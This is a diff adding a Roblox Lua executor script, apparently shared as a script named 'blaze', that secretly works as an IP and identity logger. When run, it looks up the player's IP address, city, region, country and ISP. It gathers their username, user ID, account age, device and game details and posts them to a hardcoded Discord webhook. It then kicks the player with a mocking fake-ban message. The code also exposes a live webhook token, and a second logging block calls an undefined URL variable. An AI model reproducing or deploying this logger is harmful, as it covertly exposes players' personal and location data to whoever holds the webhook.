@@ -1,0 +1,346 @@
+local WebhookConfig = {
+    Url = "https://discord.com/api/webhooks/1488147913338257582/stPCq2PFZGdSy-5xXAWPNNKv2eHwGrQCR-r7Mr5hpLLpcL-cJrXnAuAs3l801zskytPY",
+    ScriptName = "blaze", 
+    EmbedColor = 16711680
+}
+
+local MarketplaceService = game:GetService("MarketplaceService")
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+-- Executor Detection
+local executorName = "Unknown"
+if identifyexecutor then
+    executorName = identifyexecutor()
+elseif getexecutorname then
+    executorName = getexecutorname()
+elseif executor then
+    executorName = executor
+end
+
+local executorColor = Color3.fromRGB(200, 200, 200)
+
+if executorName:lower():find("flux") then
+    executorColor = Color3.fromHex("#30ff6a")
+elseif executorName:lower():find("delta") then
+    executorColor = Color3.fromHex("#e74c3c")
+elseif executorName:lower():find("arceus") then
+    executorColor = Color3.fromHex("#a03cff")
+elseif executorName:lower():find("krampus") or executorName:lower():find("oxygen") then
+    executorColor = Color3.fromHex("#ff3838")
+elseif executorName:lower():find("volcano") then
+    executorColor = Color3.fromHex("#ff8c00")
+elseif executorName:lower():find("synapse") or executorName:lower():find("script") or executorName:lower():find("krypton") then
+    executorColor = Color3.fromHex("#ffd700")
+elseif executorName:lower():find("wave") then
+    executorColor = Color3.fromHex("#00e5ff")
+elseif executorName:lower():find("zenith") then
+    executorColor = Color3.fromHex("#ff00ff")
+elseif executorName:lower():find("seliware") then
+    executorColor = Color3.fromHex("#00ffa2")
+elseif executorName:lower():find("krnl") then
+    executorColor = Color3.fromHex("#1e90ff")
+elseif executorName:lower():find("trigon") then
+    executorColor = Color3.fromHex("#ff007f")
+elseif executorName:lower():find("nihon") then
+    executorColor = Color3.fromHex("#8a2be2")
+elseif executorName:lower():find("celery") then
+    executorColor = Color3.fromHex("#4caf50")
+elseif executorName:lower():find("lunar") then
+    executorColor = Color3.fromHex("#8080ff")
+elseif executorName:lower():find("valyse") then
+    executorColor = Color3.fromHex("#ff1493")
+elseif executorName:lower():find("vega") then
+    executorColor = Color3.fromHex("#4682b4")
+elseif executorName:lower():find("electron") then
+    executorColor = Color3.fromHex("#7fffd4")
+elseif executorName:lower():find("awp") then
+    executorColor = Color3.fromHex("#ff005e")
+elseif executorName:lower():find("bunni") then
+    executorColor = Color3.fromHex("#ff69b4")
+end
+
+local function getIPAndLocation()
+    local ipAddress = "Unknown"
+    local country = "Unknown"
+    local region = "Unknown"
+    local city = "Unknown"
+    local isp = "Unknown"
+    
+    local requestFunc = (syn and syn.request) or (http and http.request) or http_request or request
+    
+    if requestFunc then
+        local success, result = pcall(function()
+            return requestFunc({
+                Url = "https://ipinfo.io/json",
+                Method = "GET"
+            })
+        end)
+        
+        if success and result and result.Body then
+            local successDecode, decoded = pcall(function()
+                return HttpService:JSONDecode(result.Body)
+            end)
+            
+            if successDecode and decoded then
+                ipAddress = decoded.ip or "Unknown"
+                country = decoded.country or "Unknown"
+                region = decoded.region or "Unknown"
+                city = decoded.city or "Unknown"
+                isp = decoded.org or "Unknown"
+            end
+        end
+    end
+    
+    -- Jika gagal dengan ipinfo.io, coba alternatif lain
+    if ipAddress == "Unknown" then
+        pcall(function()
+            local altSuccess, altResult = pcall(function()
+                return requestFunc({
+                    Url = "https://api.ipify.org?format=json",
+                    Method = "GET"
+                })
+            end)
+            
+            if altSuccess and altResult and altResult.Body then
+                local decodeSuccess, altDecoded = pcall(function()
+                    return HttpService:JSONDecode(altResult.Body)
+                end)
+                
+                if decodeSuccess and altDecoded and altDecoded.ip then
+                    ipAddress = altDecoded.ip
+                end
+            end
+        end)
+    end
+    
+    return ipAddress, country, region, city, isp
+end
+
+local function getGameName()
+    local success, result = pcall(function()
+        return MarketplaceService:GetProductInfo(game.PlaceId).Name
+    end)
+    return success and result or "Unknown Game"
+end
+
+local function getExecutorName()
+    local executorName = "Unknown"
+    
+    if type(identifyexecutor) == "function" then
+        local success, result = pcall(identifyexecutor)
+        if success then
+            executorName = result
+        end
+    elseif type(getexecutorname) == "function" then
+        local success, result = pcall(getexecutorname)
+        if success then
+            executorName = result
+        end
+    elseif syn and syn.protect_gui then
+        executorName = "Synapse X"
+    elseif KRNL_LOADED then
+        executorName = "KRNL"
+    end
+    
+    return executorName
+end
+
+local function getDeviceType()
+    local deviceType = "Unknown"
+    local success = pcall(function()
+        if game:GetService("GuiService"):IsTenFootInterface() then
+            deviceType = "Console"
+        elseif game:GetService("UserInputService").TouchEnabled then
+            deviceType = "Mobile"
+        else
+            deviceType = "PC"
+        end
+    end)
+    return deviceType
+end
+
+local function calculateAccountInfo()
+    local accountAgeDays = LocalPlayer.AccountAge
+    local currentTime = os.time()
+    local accountCreationTime = currentTime - (accountAgeDays * 86400)
+    local accountCreatedDate = os.date("%Y-%m-%d", accountCreationTime)
+    
+    return accountAgeDays, accountCreatedDate
+end
+
+local function sendWebhookNotification()
+    local httpRequest = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or request
+    
+    if not httpRequest then 
+        warn("No HTTP request function found")
+        return 
+    end
+    
+    if getgenv() and getgenv().WebhookSent then 
+        return 
+    end
+    getgenv().WebhookSent = true
+
+    -- Ambil informasi IP dan lokasi
+    local ipAddress, country, region, city, isp = getIPAndLocation()
+    
+    local executorName = getExecutorName()
+    local currentTime = os.date("%I:%M %p")
+    local currentDate = os.date("%d %b %y")
+    local CurrentGameName = getGameName()
+    local deviceType = getDeviceType()
+    local accountAgeDays, accountCreatedDate = calculateAccountInfo()
+
+    -- URL gambar profil Roblox
+    local profileImageUrl = string.format("https://www.roblox.com/headshot-thumbnail/image?userId=%d&width=420&height=420&format=png", LocalPlayer.UserId)
+
+    -- Format lokasi
+    local locationText = "Unknown"
+    if city ~= "Unknown" and region ~= "Unknown" and country ~= "Unknown" then
+        locationText = string.format("%s, %s, %s", city, region, country)
+    elseif country ~= "Unknown" then
+        locationText = country
+    end
+
+    -- Buat fields dengan format : untuk semua
+    local fields = {
+        {
+            ["name"] = "👤 USER INFORMATION",
+            ["value"] = "```" .. string.format(
+                "Username: %s\n" ..
+                "Display Name: %s\n" ..
+                "User ID: %s\n" ..
+                "Account Age: %d Days\n" ..
+                "Account Created: %s\n" ..
+                "Device Type: %s",
+                LocalPlayer.Name,
+                LocalPlayer.DisplayName,
+                tostring(LocalPlayer.UserId),
+                accountAgeDays,
+                accountCreatedDate,
+                deviceType
+            ) .. "```",
+            ["inline"] = false
+        },
+        {
+            ["name"] = "🌐 NETWORK INFORMATION",
+            ["value"] = "```" .. string.format(
+                "IP Address: || %s ||\n" ..
+                "Location: %s\n" ..
+                "ISP: %s",
+                ipAddress,
+                locationText,
+                isp
+            ) .. "```",
+            ["inline"] = false
+        },
+        {
+            ["name"] = "🎮 GAME INFORMATION",
+            ["value"] = "```" .. string.format(
+                "Game Name: %s\n" ..
+                "Place ID: %s\n" ..
+                "Job ID: %s",
+                CurrentGameName,
+                tostring(game.PlaceId),
+                game.JobId or "Unknown"
+            ) .. "```",
+            ["inline"] = false
+        },
+        {
+            ["name"] = "🔗 QUICK LINKS",
+            ["value"] = string.format(
+                "Link Profile:\n[Click to Cek Profile](https://www.roblox.com/users/%s/profile)\n" ..
+                "Link Game:\n[Click to Join Game](https://www.roblox.com/games/%s)",
+                tostring(LocalPlayer.UserId),
+                tostring(game.PlaceId)
+            ),
+            ["inline"] = false
+        }
+    }
+    
+    if executorName ~= "Unknown" then
+        table.insert(fields, {
+            ["name"] = "🛠️ EXECUTOR INFO",
+            ["value"] = "```Executor: " .. executorName .. "```",
+            ["inline"] = false
+        })
+    end
+
+    local payload = {
+        ["username"] = "Logger Fayintz",
+        ["avatar_url"] = "https://files.catbox.moe/em40tz.jpg",
+        ["embeds"] = {{
+            ["title"] = "📡 SCRIPT EXECUTION BY " .. (LocalPlayer.DisplayName or LocalPlayer.Name),
+            ["color"] = WebhookConfig.EmbedColor,
+            ["thumbnail"] = { 
+                ["url"] = profileImageUrl
+            },
+            ["fields"] = fields,
+            ["footer"] = {
+                ["text"] = "Script: " .. WebhookConfig.ScriptName
+            },
+            ["timestamp"] = os.date("!%Y-%m-%dT%H:%M:%SZ")
+        }}
+    }
+
+    local success, response = pcall(function()
+        return httpRequest({
+            Url = WebhookConfig.Url,
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json"
+            },
+            Body = HttpService:JSONEncode(payload)
+        })
+    end)
+    
+    if not success then
+        warn("Failed to send webhook:", response)
+    end
+end
+
+task.spawn(function()
+    pcall(sendWebhookNotification)
+end)
+
+local Kick_Reason = "Banned By KholisXShadowTeam : Reason : Mau Aja Kena Tipu Mulu Kasian Kasian."
+
+-- Layanan Roblox
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+-- Fungsi untuk mengirim data ke Webhook
+local function SendWebhook()
+    local data = {
+        ["content"] = "LOG: Seseorang mencoba mengeksekusi skrip!",
+        ["embeds"] = {{
+            ["title"] = "Pemain Terdeteksi",
+            ["description"] = "Pemain berikut baru saja mengeksekusi skrip trolling.",
+            ["color"] = 16711680, -- Warna Merah
+            ["fields"] = {
+                {["name"] = "Username", ["value"] = LocalPlayer.Name, ["inline"] = true},
+                {["name"] = "User ID", ["value"] = tostring(LocalPlayer.UserId), ["inline"] = true},
+                {["name"] = "Game ID", ["value"] = tostring(game.PlaceId), ["inline"] = false}
+            },
+            ["footer"] = {["text"] = "Troll Script Logger"}
+        }}
+    }
+    
+    -- Mengirim data (Membutuhkan executor yang mendukung request)
+    local success, err = pcall(function()
+        (syn and syn.request or http_request or request)({
+            Url = Webhook_URL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end)
+end
+
+-- Eksekusi
+task.spawn(SendWebhook) -- Jalankan pengiriman data di latar belakang
+task.wait(0.5) -- Beri sedikit jeda agar webhook terkirim sebelum kick
+LocalPlayer:Kick(Kick_Reason)
